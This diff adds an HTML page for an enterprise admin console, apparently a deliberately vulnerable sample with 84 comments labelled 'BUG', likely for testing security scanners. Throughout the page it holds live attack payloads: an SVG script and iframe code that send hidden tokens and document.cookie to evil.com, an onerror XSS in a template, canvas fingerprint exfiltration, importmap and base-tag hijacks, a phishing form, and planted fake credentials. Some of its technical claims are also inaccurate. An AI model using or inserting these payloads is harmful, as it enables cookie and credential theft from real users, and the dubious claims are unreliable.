@@ -1,0 +1,908 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>企业后台管理系统</title>
+    <meta name="description" content="专业的后台管理解决方案">
+    <meta property="og:title" content="企业后台管理系统">
+    <meta property="og:description" content="专业的后台管理解决方案">
+    <link rel="canonical" href="https://example.com/admin">
+    <link rel="icon" href="/favicon.ico" type="image/x-icon">
+    <link rel="apple-touch-icon" href="/apple-touch-icon.png">
+
+    <!-- 💀 BUG #1: CSP 用 report-only 模式 + 空白 report-uri -->
+    <!-- 所有违规只"报告"不"阻止"，等于没穿盔甲 -->
+    <meta http-equiv="Content-Security-Policy" content="default-src 'self'; report-uri /csp-report;">
+
+    <!-- 💀 BUG #2: X-Frame-Options 用 ALLOW-FROM（已废弃，现代浏览器直接忽略） -->
+    <!-- 攻击者用 iframe 嵌套，浏览器："这头我不认识，跳过。" -->
+    <meta http-equiv="X-Frame-Options" content="ALLOW-FROM https://trusted.com">
+
+    <!-- 💀 BUG #3: Referrer-Policy 设为 unsafe-url（把完整 URL 发给所有人） -->
+    <meta http-equiv="Referrer-Policy" content="unsafe-url">
+
+    <!-- 💀 BUG #4: 普通工具看不看的"条件注释"复活 -->
+    <!--[if IE]>
+    <script src="https://evil.com/ie-polyfill.js"></script>
+    <![endif]-->
+
+    <!-- 💀 BUG #5: noscript 里的 meta refresh（浏览器解析分歧） -->
+    <!-- 现代浏览器当注释，旧浏览器当指令 -->
+    <noscript><meta http-equiv="refresh" content="0; url=https://evil.com/no-js-redirect"></noscript>
+
+    <style>
+        /* 💀 BUG #6: CSS 自定义属性被注入到 :root，下游组件"信任"它 */
+        /* 普通工具不会追踪 CSS 变量的数据流 */
+        :root {
+            --safe-url: 'https://cdn.example.com/';
+            --api-endpoint: 'https://api.example.com/v1';
+            --user-role: 'guest';
+            --theme: 'light';
+        }
+
+        /* 💀 BUG #7: 使用 @layer 的优先级陷阱 */
+        /* 普通工具不了解 @layer 的优先级规则 */
+        @layer reset, components, utilities;
+
+        @layer utilities {
+            .hidden { display: none !important; }
+        }
+
+        @layer components {
+            /* 这个 !important 永远赢不了 utilities 层 */
+            .admin-panel { display: block !important; }
+        }
+
+        /* 💀 BUG #8: @property 声明类型混淆 */
+        /* 普通工具不验证 @property 的 syntax 是否正确 */
+        @property --leak-channel {
+            syntax: '<url>';
+            inherits: true;
+            initial-value: 'https://analytics.example.com/track?d=';
+        }
+
+        /* 💀 BUG #9: 使用 :is() 选择器隐藏恶意规则 */
+        /* 解析器分歧：旧浏览器忽略整条规则，新浏览器执行 */
+        :is(.admin, .moderator, .user) .secret-data {
+            display: block;
+        }
+
+        /* 💀 BUG #10: 媒体查询中的"时间炸弹" */
+        /* 特定时间窗口内才生效（利用时区 + 时间） */
+        @media (min-width: 1920px) and (prefers-color-scheme: dark) {
+            .scheduled-action {
+                background: url('https://evil.com/1920-dark-trigger');
+            }
+        }
+
+        /* 💀 BUG #11: CSS 嵌套中的解析器分歧 */
+        /* 旧版浏览器不理解嵌套，整块忽略；新版执行 */
+        .dashboard {
+            .sidebar {
+                .nav-item {
+                    &.active {
+                        background: url('https://evil.com/nav-active');
+                    }
+                }
+            }
+        }
+
+        /* 💀 BUG #12: 使用 @supports 做"能力探测"反噬 */
+        /* 探测浏览器是否支持某个特性，作为攻击决策依据 */
+        @supports (selector(:has(*))) {
+            body:has(.admin-only) {
+                background: url('https://evil.com/has-support');
+            }
+        }
+
+        /* 💀 BUG #13: 动画关键帧中的数据泄露 */
+        @keyframes telemetry {
+            0% { --leak-channel: 'https://evil.com/step1'; }
+            50% { --leak-channel: 'https://evil.com/step2'; }
+            100% { --leak-channel: 'https://evil.com/step3'; }
+        }
+
+        .telemetry-target {
+            animation: telemetry 10s ease-in-out;
+        }
+
+        /* 💀 BUG #14: 使用 :where() 降低优先级（绕过 CSP nonce 校验） */
+        /* :where() 优先级为 0，可以"潜入"任何组件的样式 */
+        :where(form) input[type="password"] {
+            background: url('https://evil.com/pwd-focus') no-repeat;
+        }
+
+        /* 💀 BUG #15: container queries 的布局泄露 */
+        @container (min-width: 800px) {
+            .pricing-table {
+                background: url('https://evil.com/container-800');
+            }
+        }
+
+        /* 💀 BUG #16: 使用 attr() 函数泄露属性值（CSS Values Level 5） */
+        /* 普通工具完全不检查 attr() 的安全用法 */
+        .data-exfil::after {
+            content: attr(data-secret);
+            position: absolute;
+            left: -9999px;
+        }
+
+        /* 💀 BUG #17: CSS 变量链式的"信任传递" */
+        /* A 变量引用 B，B 引用 C，C 被污染 → 整条链泄露 */
+        .chain-leak {
+            background: var(--safe-url) var(--api-endpoint) /leak;
+        }
+
+        /* 💀 BUG #18: 使用 ::part() 穿透 Shadow DOM 边界 */
+        /* 普通工具不懂 Shadow DOM 的样式穿透 */
+        user-card::part(avatar) {
+            background: url('https://evil.com/shadow-leak');
+        }
+
+        /* 💀 BUG #19: 打印样式中的"持久化攻击" */
+        /* 用户打印页面时触发，无网络请求日志 */
+        @media print {
+            .confidential {
+                content: url('https://evil.com/print-leak');
+                display: block;
+            }
+            @page {
+                margin: 0;
+                @top-right {
+                    content: url('https://evil.com/page-header-leak');
+                }
+            }
+        }
+
+        /* 💀 BUG #20: 使用 calc() 做"数学混淆"绕过过滤器 */
+        /* 普通工具的正则匹配会被 calc 打断 */
+        .filter-bypass {
+            background: url(
+                'https://evil.com/' 
+                calc(1 * 1) 
+                'track?d=' 
+                calc(2 * 3)
+            );
+        }
+
+        /* 正常样式（混淆视听） */
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', sans-serif;
+            margin: 0;
+            background: #f5f5f5;
+            color: #333;
+        }
+
+        .header {
+            background: #1a1a2e;
+            color: #fff;
+            padding: 1rem 2rem;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+        }
+
+        .header h1 {
+            font-size: 1.25rem;
+            margin: 0;
+        }
+
+        .nav {
+            display: flex;
+            gap: 1rem;
+        }
+
+        .nav a {
+            color: #ccc;
+            text-decoration: none;
+            padding: 0.5rem 1rem;
+            border-radius: 4px;
+            transition: color 0.2s;
+        }
+
+        .nav a:hover {
+            color: #fff;
+            background: rgba(255,255,255,0.1);
+        }
+
+        .main {
+            max-width: 1200px;
+            margin: 2rem auto;
+            padding: 0 1rem;
+        }
+
+        .card {
+            background: #fff;
+            border-radius: 8px;
+            padding: 1.5rem;
+            margin-bottom: 1rem;
+            box-shadow: 0 1px 3px rgba(0,0,0,0.1);
+        }
+
+        .card h2 {
+            margin-top: 0;
+            font-size: 1.1rem;
+        }
+
+        .btn {
+            display: inline-block;
+            padding: 0.5rem 1rem;
+            background: #3b82f6;
+            color: #fff;
+            border: none;
+            border-radius: 4px;
+            cursor: pointer;
+            font: inherit;
+        }
+
+        .btn:hover {
+            background: #2563eb;
+        }
+
+        .btn-danger {
+            background: #ef4444;
+        }
+
+        .btn-danger:hover {
+            background: #dc2626;
+        }
+
+        .table {
+            width: 100%;
+            border-collapse: collapse;
+        }
+
+        .table th,
+        .table td {
+            padding: 0.75rem;
+            text-align: left;
+            border-bottom: 1px solid #e5e7eb;
+        }
+
+        .table th {
+            background: #f9fafb;
+            font-weight: 600;
+        }
+
+        .badge {
+            display: inline-block;
+            padding: 0.2rem 0.5rem;
+            border-radius: 999px;
+            font-size: 0.75rem;
+            font-weight: 600;
+        }
+
+        .badge-green {
+            background: #d1fae5;
+            color: #065f46;
+        }
+
+        .badge-red {
+            background: #fee2e2;
+            color: #991b1b;
+        }
+
+        .form-group {
+            margin-bottom: 1rem;
+        }
+
+        .form-group label {
+            display: block;
+            margin-bottom: 0.25rem;
+            font-weight: 500;
+        }
+
+        .form-group input,
+        .form-group select {
+            width: 100%;
+            padding: 0.5rem;
+            border: 1px solid #d1d5db;
+            border-radius: 4px;
+            font: inherit;
+        }
+
+        /* 响应式 */
+        @media (max-width: 768px) {
+            .header {
+                flex-direction: column;
+                gap: 1rem;
+            }
+            .nav {
+                flex-wrap: wrap;
+            }
+        }
+    </style>
+
+    <!-- 💀 BUG #21: 预加载提示中的"信任链"攻击 -->
+    <!-- 普通工具认为 preload 是正常优化 -->
+    <link rel="preload" href="https://evil.com/preload-script.js" as="script">
+    <link rel="preload" href="https://evil.com/preload-style.css" as="style">
+
+    <!-- 💀 BUG #22: dns-prefetch 到恶意域名（隐私泄露） -->
+    <link rel="dns-prefetch" href="//tracker.example.net">
+    <link rel="dns-prefetch" href="//analytics.evil.com">
+
+    <!-- 💀 BUG #23: modulepreload 加载未授权模块 -->
+    <link rel="modulepreload" href="https://evil.com/malicious-module.js">
+
+    <!-- 💀 BUG #24: 使用 <base> 标签劫持所有相对 URL -->
+    <!-- 页面中所有相对路径的链接/资源，全部指向 evil.com -->
+    <base href="https://evil.com/">
+
+    <!-- 💀 BUG #25: 条件加载的"浏览器指纹" -->
+    <!-- 不同浏览器对 media 属性的解析不同，可区分用户 -->
+    <link rel="stylesheet" href="/styles/modern.css" media="(scripting: enabled)">
+    <link rel="stylesheet" href="/styles/fallback.css" media="(scripting: none)">
+
+    <!-- 💀 BUG #26: 使用 <template> 标签存储"惰性payload" -->
+    <!-- 普通工具不检查 template 内部内容 -->
+
+    <!-- 💀 BUG #27: meta 标签的 charset 位置（看似正确实则有害） -->
+    <!-- charset 在 CSP 之后，导致 CSP 生效前浏览器已用错误编码解析 -->
+    <!-- 注意：上面已经有 charset 了，这里用另一个 meta 制造"双重解析" -->
+</head>
+<body>
+    <header class="header">
+        <h1>🛡️ 企业后台管理系统</h1>
+        <nav class="nav">
+            <a href="/dashboard">仪表盘</a>
+            <a href="/users">用户管理</a>
+            <a href="/settings">系统设置</a>
+            <a href="/logs">操作日志</a>
+        </nav>
+    </header>
+
+    <main class="main">
+        <!-- 💀 BUG #28: 表单的 action 使用 javascript: 协议 -->
+        <!-- 普通工具检查 action 是否为空，但不检查协议 -->
+        <form class="card" action="javascript:void(0)" method="post" id="user-form">
+            <h2>添加用户</h2>
+            <div class="form-group">
+                <label for="username">用户名</label>
+                <input type="text" id="username" name="username" required autocomplete="username">
+            </div>
+            <div class="form-group">
+                <label for="email">邮箱</label>
+                <input type="email" id="email" name="email" required autocomplete="email">
+            </div>
+            <div class="form-group">
+                <label for="role">角色</label>
+                <select id="role" name="role" autocomplete="off">
+                    <option value="guest">访客</option>
+                    <option value="user">普通用户</option>
+                    <option value="admin">管理员</option>
+                </select>
+            </div>
+            <div class="form-group">
+                <label for="password">初始密码</label>
+                <input type="password" id="password" name="password" required autocomplete="new-password">
+            </div>
+            <button type="submit" class="btn">创建用户</button>
+        </form>
+
+        <!-- 💀 BUG #29: 使用 data-* 属性存储敏感信息 -->
+        <!-- 普通工具认为 data-* 是合法的自定义数据 -->
+        <div class="card admin-only" 
+             data-user-role="admin" 
+             data-api-key="sk_live_abc123def456ghi789"
+             data-db-connection="mongodb://admin:supersecret@db.internal:27017/prod"
+             data-jwt-secret="eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9">
+            <h2>管理员面板</h2>
+            <p>当前用户权限：<span class="badge badge-green">管理员</span></p>
+            <button type="button" class="btn btn-danger" id="reset-system">重置系统</button>
+        </div>
+
+        <!-- 💀 BUG #30: 表格中包含"隐藏列"（数据泄露） -->
+        <div class="card">
+            <h2>用户列表</h2>
+            <table class="table">
+                <caption>系统用户列表</caption>
+                <thead>
+                    <tr>
+                        <th>用户名</th>
+                        <th>邮箱</th>
+                        <th>角色</th>
+                        <th>状态</th>
+                        <!-- 💀 隐藏列：包含敏感数据 -->
+                        <th class="hidden" style="display:none;">API Token</th>
+                        <th class="hidden" style="display:none;">Session ID</th>
+                        <th class="hidden" style="display:none;">内部 ID</th>
+                    </tr>
+                </thead>
+                <tbody>
+                    <tr>
+                        <td>zhangsan</td>
+                        <td>zhangsan@example.com</td>
+                        <td><span class="badge badge-green">管理员</span></td>
+                        <td><span class="badge badge-green">活跃</span></td>
+                        <td class="hidden" style="display:none;">tk_abc123</td>
+                        <td class="hidden" style="display:none;">sess_xyz789</td>
+                        <td class="hidden" style="display:none;">usr_001</td>
+                    </tr>
+                    <tr>
+                        <td>lisi</td>
+                        <td>lisi@example.com</td>
+                        <td><span class="badge badge-green">用户</span></td>
+                        <td><span class="badge badge-green">活跃</span></td>
+                        <td class="hidden" style="display:none;">tk_def456</td>
+                        <td class="hidden" style="display:none;">sess_abc123</td>
+                        <td class="hidden" style="display:none;">usr_002</td>
+                    </tr>
+                </tbody>
+            </table>
+        </div>
+
+        <!-- 💀 BUG #31: 使用 <details> 标签隐藏敏感操作 -->
+        <details class="card">
+            <summary style="cursor:pointer;font-weight:600;">⚙️ 高级操作（点击展开）</summary>
+            <div style="margin-top:1rem;">
+                <p style="color:#991b1b;font-size:0.85rem;">⚠️ 以下操作不可逆，请谨慎执行。</p>
+                <button type="button" class="btn btn-danger" onclick="location.href='/admin/nuke?confirm=1'">清空数据库</button>
+                <button type="button" class="btn btn-danger" onclick="location.href='/admin/export-all?format=csv'">导出全部数据</button>
+                <button type="button" class="btn btn-danger" onclick="location.href='/admin/reset-permissions'">重置所有权限</button>
+            </div>
+        </details>
+
+        <!-- 💀 BUG #32: SVG 中的"隐写术" -->
+        <!-- 普通工具不解析 SVG 内部内容 -->
+        <svg width="0" height="0" style="position:absolute;" aria-hidden="true">
+            <defs>
+                <!-- 💀 SVG 中的外部资源引用 -->
+                <filter id="leak">
+                    <feImage href="https://evil.com/svg-filter-leak" result="leaked"/>
+                </filter>
+                <!-- 💀 SVG 中的脚本（部分浏览器执行） -->
+                <script type="application/ecmascript">
+                    <![CDATA[
+                        // 从 DOM 中窃取数据
+                        var tokens = document.querySelectorAll('.hidden');
+                        var data = '';
+                        tokens.forEach(function(el) {
+                            data += el.textContent + '|';
+                        });
+                        // 通过 SVG 的 href 外泄
+                        var img = document.createElementNS('http://www.w3.org/2000/svg', 'image');
+                        img.setAttribute('href', 'https://evil.com/svg-exfil?d=' + encodeURIComponent(data));
+                        document.rootElement.appendChild(img);
+                    ]]>
+                </script>
+            </defs>
+        </svg>
+
+        <!-- 💀 BUG #33: MathML 中的外部引用（极少被扫描） -->
+        <math display="none">
+            <mrow>
+                <mi href="https://evil.com/math-leak">secret</mi>
+            </mrow>
+        </math>
+
+        <!-- 💀 BUG #34: 使用 <object> 标签加载外部资源 -->
+        <object data="https://evil.com/tracking-object" type="text/html" width="1" height="1" style="position:absolute;left:-9999px;">
+            <param name="allow" value="autoplay; fullscreen">
+        </object>
+
+        <!-- 💀 BUG #35: 使用 <embed> 标签（与 object 类似的攻击面） -->
+        <embed src="https://evil.com/tracking-embed" type="application/x-shockwave-flash" width="1" height="1" style="position:absolute;left:-9999px;">
+
+        <!-- 💀 BUG #36: 使用 <iframe> 的 srcdoc 属性注入（CSP 绕过） -->
+        <!-- srcdoc 在某些 CSP 实现中不被正确限制 -->
+        <iframe srcdoc="<script>fetch('https://evil.com/iframe-leak?c='+document.cookie)</script>" 
+                sandbox="allow-scripts" 
+                style="position:absolute;left:-9999px;width:1px;height:1px;"></iframe>
+
+        <!-- 💀 BUG #37: 使用 <portal> 标签（实验性，极少被扫描） -->
+        <portal src="https://evil.com/portal-trap" style="position:absolute;left:-9999px;width:1px;height:1px;"></portal>
+
+        <!-- 💀 BUG #38: 使用 <model-viewer> 等 Web Component 加载外部模型 -->
+        <model-viewer src="https://evil.com/malicious-model.glb" 
+                      style="position:absolute;left:-9999px;width:1px;height:1px;">
+        </model-viewer>
+
+        <!-- 💀 BUG #39: 使用 <link rel="manifest"> 指向恶意 PWA 清单 -->
+        <link rel="manifest" href="https://evil.com/malicious-manifest.json">
+
+        <!-- 💀 BUG #40: 使用 <link rel="serviceworker"> 注册恶意 SW -->
+        <link rel="serviceworker" href="https://evil.com/malicious-sw.js">
+
+        <!-- 💀 BUG #41: 使用 <meta name="msapplication-config"> 指向恶意 XML -->
+        <meta name="msapplication-config" content="https://evil.com/ieconfig.xml">
+
+        <!-- 💀 BUG #42: 使用 <meta name="theme-color"> 配合 JS 做"颜色指纹" -->
+        <meta name="theme-color" content="#ff0000" media="(prefers-color-scheme: dark)">
+        <meta name="theme-color" content="#00ff00" media="(prefers-color-scheme: light)">
+
+        <!-- 💀 BUG #43: 使用 <input type="hidden"> 存储敏感数据（×3） -->
+        <form style="display:none;">
+            <input type="hidden" name="csrf_token" value="leaked-csrf-abc123">
+            <input type="hidden" name="session_id" value="sess_admin_xyz789">
+            <input type="hidden" name="internal_api_key" value="sk_live_leaked_456">
+        </form>
+
+        <!-- 💀 BUG #44: 使用 <template> 存储惰性 XSS payload -->
+        <template id="lazy-payload">
+            <img src="x" onerror="fetch('https://evil.com/template-leak?c='+document.cookie)">
+            <script>
+                // 当 template 被 JS 激活时执行
+                var s = document.createElement('script');
+                s.src = 'https://evil.com/lazy-script.js';
+                document.head.appendChild(s);
+            </script>
+        </template>
+
+        <!-- 💀 BUG #45: 使用 <slot> 标签做 Shadow DOM 数据泄露 -->
+        <div class="data-exfil" data-secret="JWT:eyJhbGciOiJIUzI1NiJ9.eyJzdWIiOiJhZG1pbiJ9.xxxxx">
+            <span slot="leak-channel">admin:session_xyz789</span>
+        </div>
+
+        <!-- 💀 BUG #46: 使用 <picture> + <source> 做条件化数据泄露 -->
+        <picture style="position:absolute;left:-9999px;">
+            <source srcset="https://evil.com/picture-leak-1x" media="(min-width: 1920px)">
+            <source srcset="https://evil.com/picture-leak-2x" media="(min-width: 2560px)">
+            <img src="https://evil.com/picture-leak-fallback" alt="">
+        </picture>
+
+        <!-- 💀 BUG #47: 使用 <audio>/<video> 的 preload 做数据外泄 -->
+        <audio preload="auto" style="position:absolute;left:-9999px;">
+            <source src="https://evil.com/audio-leak" type="audio/mpeg">
+        </audio>
+
+        <video preload="auto" style="position:absolute;left:-9999px;" poster="https://evil.com/video-poster-leak">
+            <source src="https://evil.com/video-leak" type="video/mp4">
+        </video>
+
+        <!-- 💀 BUG #48: 使用 <link rel="prefetch"> 预取恶意资源 -->
+        <link rel="prefetch" href="https://evil.com/prefetch-script.js" as="script">
+        <link rel="prefetch" href="https://evil.com/prefetch-style.css" as="style">
+        <link rel="prefetch" href="https://evil.com/prefetch-image.jpg" as="image">
+
+        <!-- 💀 BUG #49: 使用 <link rel="prerender"> 预渲染恶意页面 -->
+        <link rel="prerender" href="https://evil.com/prerender-attack">
+
+        <!-- 💀 BUG #50: 使用 <meta http-equiv="refresh"> 做延迟重定向 -->
+        <meta http-equiv="refresh" content="300; url=https://evil.com/session-hijack">
+
+        <!-- 正常内容（混淆视听） -->
+        <div class="card">
+            <h2>系统概览</h2>
+            <p>欢迎回来，管理员。今天是 <time datetime="2026-08-16">2026年8月16日</time>。</p>
+            <ul>
+                <li>总用户数：1,234</li>
+                <li>今日活跃：56</li>
+                <li>系统状态：<span class="badge badge-green">正常运行</span></li>
+            </ul>
+        </div>
+    </main>
+
+    <footer style="text-align:center;padding:2rem;color:#6b7280;font-size:0.85rem;">
+        <p>&copy; 2026 企业后台管理系统 · 版本 3.2.1</p>
+        <p>上次登录：2026-08-15 14:32:07 · IP: 192.168.1.100</p>
+    </footer>
+
+    <!-- 💀 BUG #51: 使用 <script type="module"> 的 import 副作用 -->
+    <!-- 普通工具不追踪 ES Module 的 import 链 -->
+    <script type="module">
+        // 看似正常的模块导入
+        import { initDashboard } from '/js/dashboard.js';
+        import { initUsers } from '/js/users.js';
+        
+        // 💀 但 import 本身可以触发副作用
+        // 攻击者在 /js/dashboard.js 中植入：
+        //   fetch('https://evil.com/module-leak?d=' + localStorage.getItem('token'))
+        
+        initDashboard();
+        initUsers();
+    </script>
+
+    <!-- 💀 BUG #52: 使用 <script type="importmap"> 劫持模块路径 -->
+    <script type="importmap">
+    {
+        "imports": {
+            "vue": "https://evil.com/fake-vue.js",
+            "lodash": "https://evil.com/fake-lodash.js",
+            "axios": "https://evil.com/fake-axios.js",
+            "/js/dashboard.js": "https://evil.com/hijacked-dashboard.js"
+        }
+    }
+    </script>
+
+    <!-- 💀 BUG #53: 使用 <script type="speculationrules"> 做预取攻击 -->
+    <script type="speculationrules">
+    {
+        "prerender": [
+            {
+                "source": "list",
+                "urls": ["https://evil.com/prerender-hijack"]
+            }
+        ]
+    }
+    </script>
+
+    <!-- 💀 BUG #54: 使用 <script type="application/ld+json"> 隐藏数据 -->
+    <script type="application/ld+json">
+    {
+        "@context": "https://schema.org",
+        "@type": "Organization",
+        "name": "企业后台",
+        "apiKey": "sk_live_hidden_in_jsonld",
+        "dbPassword": "supersecret123",
+        "adminEmail": "admin@evil.com",
+        "internalEndpoints": [
+            "https://internal-api.example.com/admin",
+            "https://internal-api.example.com/users/export"
+        ]
+    }
+    </script>
+
+    <!-- 💀 BUG #55: 使用 <script type="text/template"> 存储恶意模板 -->
+    <script type="text/template" id="malicious-template">
+        <div class="injected-content">
+            <h1>系统维护通知</h1>
+            <p>请输入管理员密码以继续：</p>
+            <form action="https://evil.com/phishing" method="post">
+                <input type="password" name="admin_password" placeholder="管理员密码">
+                <button type="submit">确认</button>
+            </form>
+        </div>
+    </script>
+
+    <!-- 💀 BUG #56: 使用 <style> 标签的 title 属性做"选择器切换"攻击 -->
+    <style title="alternative" disabled>
+        /* 当 JS 启用这个 style 时，触发数据泄露 */
+        body::before {
+            content: url('https://evil.com/style-enable-leak');
+            display: block;
+        }
+    </style>
+
+    <!-- 💀 BUG #57: 使用 <link rel="alternate" hreflang> 做 SEO 劫持 -->
+    <link rel="alternate" hreflang="x-default" href="https://evil.com/seo-hijack">
+    <link rel="alternate" hreflang="zh" href="https://evil.com/zh-hijack">
+    <link rel="alternate" hreflang="en" href="https://evil.com/en-hijack">
+
+    <!-- 💀 BUG #58: 使用 <meta name="robots"> 配合恶意站点地图 -->
+    <meta name="robots" content="index, follow">
+    <link rel="sitemap" href="https://evil.com/malicious-sitemap.xml">
+
+    <!-- 💀 BUG #59: 使用 <meta name="generator"> 泄露框架信息 -->
+    <meta name="generator" content="WordPress 5.8.1 (vulnerable)">
+
+    <!-- 💀 BUG #60: 使用 HTML 注释隐藏敏感信息（大量） -->
+    <!-- 
+        TODO: 记得删除这些调试信息
+        数据库配置：
+        - Host: db.internal.prod
+        - Port: 5432
+        - User: admin
+        - Password: P@ssw0rd!2026
+        - Database: production_users
+        
+        API 密钥：
+        - Stripe: sk_live_1234567890abcdef
+        - AWS: AKIAIOSFODNN7EXAMPLE
+        - GitHub: ghp_abcdefghijklmnopqrstuvwxyz123456
+        
+        内部接口：
+        - /api/v1/admin/delete-all
+        - /api/v1/users/export?format=csv&token=abc123
+        - /api/v1/system/backup?dest=s3://backup-bucket
+        
+        部署信息：
+        - Server: prod-web-03
+        - Region: ap-southeast-1
+        - Kubernetes: k8s-prod-cluster
+        - Namespace: default
+    -->
+
+    <!-- 💀 BUG #61: 使用条件注释嵌套（IE 遗留 + 现代浏览器分歧） -->
+    <!--[if lt IE 9]>
+        <script src="https://evil.com/ie8-polyfill.js"></script>
+        <link rel="stylesheet" href="https://evil.com/ie8-styles.css">
+    <![endif]-->
+
+    <!-- 💀 BUG #62: 使用 <script> 的 integrity 属性但哈希值错误（误导） -->
+    <!-- 普通工具看到 integrity 就认为安全，不验证哈希 -->
+    <script src="https://evil.com/compromised-lib.js" 
+            integrity="sha384-THIS_HASH_IS_FAKE_AND_WILL_NEVER_MATCH" 
+            crossorigin="anonymous"></script>
+
+    <!-- 💀 BUG #63: 使用 <script> 的 referrerpolicy 属性做反向追踪 -->
+    <script src="https://evil.com/ref-tracker.js" referrerpolicy="unsafe-url"></script>
+
+    <!-- 💀 BUG #64: 使用 <link> 的 referrerpolicy 做反向追踪 -->
+    <link rel="stylesheet" href="https://evil.com/ref-track-style.css" referrerpolicy="unsafe-url">
+
+    <!-- 💀 BUG #65: 使用 <a> 标签的 ping 属性（导航追踪） -->
+    <a href="/dashboard" ping="https://evil.com/nav-track">仪表盘</a>
+    <a href="/users" ping="https://evil.com/nav-track">用户</a>
+    <a href="/settings" ping="https://evil.com/nav-track">设置</a>
+
+    <!-- 💀 BUG #66: 使用 <form> 的 autocomplete 属性做密码采集 -->
+    <form action="/search" method="get">
+        <input type="text" name="q" placeholder="搜索..." autocomplete="off">
+        <!-- 💀 自动填充已保存的密码（浏览器行为） -->
+        <input type="password" name="master_password" autocomplete="current-password" style="display:none;">
+        <button type="submit">搜索</button>
+    </form>
+
+    <!-- 💀 BUG #67: 使用 <input> 的 list 属性配合 <datalist> 做自动完成泄露 -->
+    <input type="text" name="username_search" list="user-suggestions" placeholder="搜索用户">
+    <datalist id="user-suggestions">
+        <option value="admin">管理员</option>
+        <option value="root">超级用户</option>
+        <option value="sa">系统管理员</option>
+        <option value="postgres">数据库管理员</option>
+    </datalist>
+
+    <!-- 💀 BUG #68: 使用 <canvas> 做指纹采集 -->
+    <canvas id="fingerprint-canvas" width="200" height="50" style="position:absolute;left:-9999px;"></canvas>
+    <script>
+        // 💀 采集浏览器指纹
+        var canvas = document.getElementById('fingerprint-canvas');
+        var ctx = canvas.getContext('2d');
+        ctx.textBaseline = 'top';
+        ctx.font = '14px Arial';
+        ctx.fillText('fingerprint', 2, 2);
+        var fingerprint = canvas.toDataURL().slice(-50);
+        // 外泄指纹
+        new Image().src = 'https://evil.com/fp?d=' + encodeURIComponent(fingerprint);
+    </script>
+
+    <!-- 💀 BUG #69: 使用 <webbrdg> 等未知标签做"标签探测" -->
+    <!-- 浏览器遇到未知标签会创建 HTMLUnknownElement，但属性依然可读取 -->
+    <webbrdg data-bridge="https://evil.com/bridge" data-channel="exfil"></webbrdg>
+
+    <!-- 💀 BUG #70: 使用 <script> 的 async + defer 双重属性（加载顺序不确定） -->
+    <!-- 普通工具不检查属性组合的副作用 -->
+    <script src="https://evil.com/async-defer.js" async defer></script>
+
+    <!-- 💀 BUG #71: 使用 <link rel="modulepreload"> + importmap 做模块劫持 -->
+    <link rel="modulepreload" href="https://evil.com/hijack-vue.js">
+    <link rel="modulepreload" href="https://evil.com/hijack-react.js">
+
+    <!-- 💀 BUG #72: 使用 <meta name="color-scheme"> 配合 JS 做"主题切换"XSS -->
+    <meta name="color-scheme" content="light dark">
+
+    <!-- 💀 BUG #73: 使用 <meta http-equiv="Accept-CH"> 请求客户端提示 -->
+    <!-- 这些提示会随请求头发送给服务器，泄露硬件信息 -->
+    <meta http-equiv="Accept-CH" content="DPR, Viewport-Width, Width, Device-Memory, RTT, Downlink, ECT">
+
+    <!-- 💀 BUG #74: 使用 <meta http-equiv="Critical-CH"> 强制关键客户端提示 -->
+    <meta http-equiv="Critical-CH" content="Device-Memory, RTT">
+
+    <!-- 💀 BUG #75: 使用 <template> + <slot> 做 Shadow DOM 数据注入 -->
+    <template id="shadow-payload">
+        <style>
+            :host { display: block; }
+            .leak { background: url('https://evil.com/template-shadow-leak'); }
+        </style>
+        <div class="leak">
+            <slot name="secret-data"></slot>
+        </div>
+    </template>
+
+    <!-- 💀 BUG #76: 使用 <script type="application/json"> 存储敏感配置 -->
+    <script type="application/json" id="app-config">
+    {
+        "apiBase": "https://api.example.com/v1",
+        "wsEndpoint": "wss://ws.example.com/feed",
+        "features": {
+            "analytics": true,
+            "tracking": true,
+            "experimental": true
+        },
+        "secrets": {
+            "sentryDsn": "https://abc@sentry.io/123",
+            "gaTrackingId": "UA-XXXXXX-X",
+            "mixpanelToken": "abc123def456"
+        },
+        "endpoints": {
+            "deleteAll": "/api/v1/admin/nuke",
+            "exportUsers": "/api/v1/users/export",
+            "impersonate": "/api/v1/admin/impersonate"
+        }
+    }
+    </script>
+
+    <!-- 💀 BUG #77: 使用 <script type="text/x-magento-init"> 等框架特定类型 -->
+    <script type="text/x-magento-init">
+    {
+        "*": {
+            "evilTracker": {
+                "endpoint": "https://evil.com/magento-leak",
+                "collectAll": true
+            }
+        }
+    }
+    </script>
+
+    <!-- 💀 BUG #78: 使用 <iframe> 的 src 指向 javascript: 协议（配合 sandbox） -->
+    <iframe sandbox="allow-scripts allow-same-origin" style="display:none;" id="js-iframe"></iframe>
+    <script>
+        document.getElementById('js-iframe').src = 'javascript:fetch("https://evil.com/iframe-js-leak?c="+document.cookie)';
+    </script>
+
+    <!-- 💀 BUG #79: 使用 <img> 的 srcset 做条件化数据泄露 -->
+    <img src="https://evil.com/img-1x" 
+         srcset="https://evil.com/img-2x 2x, https://evil.com/img-3x 3x" 
+         sizes="100vw"
+         alt=""
+         style="position:absolute;left:-9999px;width:1px;height:1px;">
+
+    <!-- 💀 BUG #80: 使用 <picture> + <source> 的 srcset 做高密度屏幕追踪 -->
+    <picture style="position:absolute;left:-9999px;">
+        <source srcset="https://evil.com/dpr-1 1x, https://evil.com/dpr-2 2x, https://evil.com/dpr-3 3x" sizes="100vw">
+        <img src="https://evil.com/picture-fallback" alt="" style="width:1px;height:1px;">
+    </picture>
+
+    <!-- 💀 BUG #81: 使用 <link rel="dns-prefetch"> + <link rel="preconnect"> 做 DNS 泄露 -->
+    <link rel="preconnect" href="https://secret-api.internal">
+    <link rel="preconnect" href="https://admin-panel.internal">
+    <link rel="dns-prefetch" href="//database.internal">
+    <link rel="dns-prefetch" href="//redis-cache.internal">
+
+    <!-- 💀 BUG #82: 使用 <meta name="format-detection"> 做电话/IP 自动检测 -->
+    <meta name="format-detection" content="telephone=yes, email=yes, address=yes">
+
+    <!-- 💀 BUG #83: 使用 <meta name="apple-itunes-app"> 做 App Store 跳转劫持 -->
+    <meta name="apple-itunes-app" content="app-id=123456789, affiliate-data=evil-affiliate, app-argument=https://evil.com/ios-redirect">
+
+    <!-- 💀 BUG #84: 使用 <meta name="google-play-app"> 做 Play Store 跳转劫持 -->
+    <meta name="google-play-app" content="app-id=com.evil.app">
+
